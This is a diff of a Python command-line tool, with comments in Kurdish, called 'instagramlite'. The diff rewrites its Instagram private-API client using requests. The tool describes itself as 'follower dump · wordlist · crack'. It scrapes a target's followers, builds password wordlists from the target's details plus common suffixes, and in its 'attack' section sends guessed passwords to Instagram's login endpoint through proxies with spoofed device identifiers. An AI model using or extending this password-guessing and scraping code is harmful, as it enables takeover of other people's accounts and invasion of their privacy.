@@ -1,12 +1,15 @@
 #!/usr/bin/env python3
 """
-instagramlite — CLIـی interactive
+instagramlite — CLIـی interactive   (بەبێ instagrapi، تەنها requests)
   python instagramlite.py
 """
 
 import json, os, random, re, sys, threading, time, unicodedata, uuid
 from concurrent.futures import ThreadPoolExecutor
 from pathlib import Path
+from types import SimpleNamespace
+
+import requests
 
 ROOT = Path("data")
 ROOT.mkdir(exist_ok=True)
@@ -22,6 +25,9 @@ SUFFIX = ["", "123", "1234", "12345", "123456", "1", "12", "1234567", "0",
           "01", "07", "007", "69", "99", "111", "321", "!", "!!", "@", "_", "."]
 UA = ("Instagram 269.0.0.18.75 Android (30/11; 320dpi; 720x1467; samsung; "
       "SM-A013G; a3core; qcom; en_US; 440353357")
+APP_ID = "936619743392459"
+API = "https://i.instagram.com/api/v1"
+WEB = "https://www.instagram.com"
 
 C = sys.stdout.isatty()
 def cl(c, s): return f"\033[{c}m{s}\033[0m" if C else s
@@ -80,6 +86,109 @@ def tokens(txt, n=3):
 
 
 # =========================================================================== #
+class IGError(Exception):
+    pass
+
+
+class IG:
+    """کلایەنتێکی زۆر بچووک بۆ private API ـی ئینستاگرام."""
+
+    def __init__(self, sessionid, proxy=None):
+        self.proxy = proxy
+        self.uid = None
+        self.rank_token = None
+        self.delay = (2, 6)
+        self.csrf = "".join(random.choices("abcdefghijklmnopqrstuvwxyz0123456789", k=32))
+        self.s = requests.Session()
+        self.s.cookies.set("sessionid", sessionid, domain=".instagram.com")
+        self.s.cookies.set("csrftoken", self.csrf, domain=".instagram.com")
+        self.s.headers.update({
+            "User-Agent": UA,
+            "X-IG-App-ID": APP_ID,
+            "X-IG-Capabilities": "3brTvx0=",
+            "X-IG-Connection-Type": "WIFI",
+            "X-IG-Bandwidth-TotalBytes-B": "0",
+            "X-IG-Bandwidth-TotalTime-MS": "0",
+            "X-IG-Connection-Speed": "-1kbps",
+            "Accept": "*/*",
+            "Accept-Language": "en-US",
+            "X-CSRFToken": self.csrf,
+            "X-Requested-With": "XMLHttpRequest",
+            "Origin": WEB,
+            "Referer": WEB + "/",
+        })
+
+    # ------------------------------------------------------------------ core --
+    def _sleep(self):
+        time.sleep(random.uniform(*self.delay))
+
+    def _req(self, method, url, params=None):
+        last = None
+        for attempt in range(3):
+            try:
+                r = self.s.request(
+                    method, url, params=params, timeout=30,
+                    proxies=({"http": self.proxy, "https": self.proxy} if self.proxy else None),
+                )
+            except requests.RequestException as e:
+                last = IGError(f"network: {type(e).__name__}")
+                time.sleep(3 * (attempt + 1))
+                continue
+
+            body = r.text[:600]
+            if '"checkpoint_required"' in body:
+                raise IGError("checkpoint — لە براوزەرەکەت پشتڕاستی بکەرەوە")
+            if r.status_code in (401, 403) or '"login_required"' in body:
+                raise IGError("session بەسەرچووە — دووبارە لۆگین بکە")
+            if r.status_code == 429:
+                last = IGError("rate limited (429)")
+                time.sleep(30 * (attempt + 1))
+                continue
+            if r.status_code >= 400:
+                last = IGError(f"HTTP {r.status_code}")
+                time.sleep(2 * (attempt + 1))
+                continue
+            try:
+                return r.json()
+            except ValueError:
+                raise IGError("وەڵامی JSON نادروست")
+
+        raise last or IGError("سەرکەوتوو نەبوو")
+
+    def get(self, path, params=None):
+        url = path if path.startswith("http") else API + path
+        return self._req("GET", url, params)
+
+    # ------------------------------------------------------------- endpoints --
+    def account_info(self):
+        u = self.get("/accounts/current_user/", {"edit": "true"})["user"]
+        self.uid = u["pk"]
+        self.rank_token = f"{u['pk']}_{uuid.uuid4()}"
+        return SimpleNamespace(**u)
+
+    def user_id_from_username(self, username):
+        username = username.lstrip("@")
+        try:
+            j = self.get(f"{WEB}/api/v1/users/web_profile_info/", {"username": username})
+            uid = (j.get("data") or {}).get("user", {}).get("id")
+            if uid:
+                return str(uid)
+        except IGError:
+            pass
+        return str(self.get(f"/users/{username}/usernameinfo/")["user"]["pk"])
+
+    def user_info(self, uid):
+        return SimpleNamespace(**self.get(f"/users/{uid}/info/")["user"])
+
+    def page(self, uid, kind, max_id=None):
+        params = {"count": 200, "rank_token": self.rank_token or str(uuid.uuid4()),
+                  "search_query": ""}
+        if max_id:
+            params["max_id"] = max_id
+        return self.get(f"/friendships/{uid}/{kind}/", params)
+
+
+# =========================================================================== #
 class App:
     def __init__(self):
         self.cl = None
@@ -88,8 +197,6 @@ class App:
 
     # ---------------------------------------------------------------- login --
     def login(self):
-        from instagrapi import Client
-
         head("لۆگین")
         sid = None
         if SESSION_FILE.exists():
@@ -110,16 +217,17 @@ class App:
                 err("sessionid پێویستە")
                 return False
 
-        self.cl = Client()
-        self.cl.delay_range = [2, 6]
+        self.cl = IG(sid)
         try:
-            self.cl.login_by_sessionid(sid)
             me = self.cl.account_info()
-        except Exception as e:
-            err(f"لۆگین سەرنەکەوت: {type(e).__name__}")
+        except IGError as e:
+            err(f"لۆگین سەرنەکەوت: {e}")
             if SESSION_FILE.exists():
                 SESSION_FILE.unlink()
                 dim("sessionـە پاشەکەوتکراوەکە سڕایەوە")
+            return False
+        except Exception as e:
+            err(f"لۆگین سەرنەکەوت: {type(e).__name__}")
             return False
 
         SESSION_FILE.write_text(sid)
@@ -134,11 +242,7 @@ class App:
     def paginate(self, uid, kind):
         users, max_id = {}, None
         while True:
-            params = {"count": 200, "rank_token": getattr(self.cl, "rank_token", ""),
-                      "search_query": ""}
-            if max_id:
-                params["max_id"] = max_id
-            res = self.cl.private_request(f"friendships/{uid}/{kind}/", params=params)
+            res = self.cl.page(uid, kind, max_id)
             batch = res.get("users") or []
             for u in batch:
                 users[str(u["pk"])] = u
@@ -157,14 +261,14 @@ class App:
             return
         try:
             uid = self.cl.user_id_from_username(name)
-        except Exception as e:
-            err(f"target نەدۆزرایەوە ({type(e).__name__})")
+        except IGError as e:
+            err(f"target نەدۆزرایەوە ({e})")
             return
 
         try:
             info = self.cl.user_info(uid)
-        except Exception as e:
-            err(f"زانیاری نەهات ({type(e).__name__})")
+        except IGError as e:
+            err(f"زانیاری نەهات ({e})")
             return
 
         print()
@@ -201,8 +305,8 @@ class App:
         except KeyboardInterrupt:
             err("dump پچڕا")
             return
-        except Exception as e:
-            err(f"dump شکا: {type(e).__name__} — {e}")
+        except IGError as e:
+            err(f"dump شکا: {e}")
             return
 
         def save(users, n):
@@ -268,7 +372,6 @@ class App:
             if p and gen.get(p, -1) < s:
                 gen[p] = s
 
-        # بلۆکی سەرەکی
         for s, t in scored:
             if s < 70:
                 continue
@@ -358,17 +461,16 @@ class App:
 
     # ---------------------------------------------------------------- attack --
     def try_login(self, pw, proxy, device, guid):
-        import requests
         s = requests.Session()
         s.headers.update({
-            "User-Agent": UA, "X-IG-App-ID": "936619743392459",
+            "User-Agent": UA, "X-IG-App-ID": APP_ID,
             "X-IG-Capabilities": "3brTvx0=", "X-IG-Connection-Type": "WIFI",
             "Accept-Language": "en-US",
             "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8",
         })
         if proxy:
             s.proxies = {"http": proxy, "https": proxy}
-        r = s.post("https://i.instagram.com/api/v1/accounts/login/", timeout=30, data={
+        r = s.post(f"{API}/accounts/login/", timeout=30, data={
             "username": self.target,
             "enc_password": f"#PWD_INSTAGRAM_BROWSER:0:{int(time.time())}:{pw}",
             "device_id": device, "guid": guid, "login_attempt_count": 0,
@@ -518,12 +620,6 @@ class App:
 
 
 def main():
-    try:
-        import instagrapi, requests  # noqa
-    except ImportError as e:
-        print(f"\n  پێویستە: pip install instagrapi requests   ({e})\n")
-        sys.exit(1)
-
     print()
     print(cl("1;95", "  instagramlite"))
     print(cl("90", "  follower dump · wordlist · crack"))
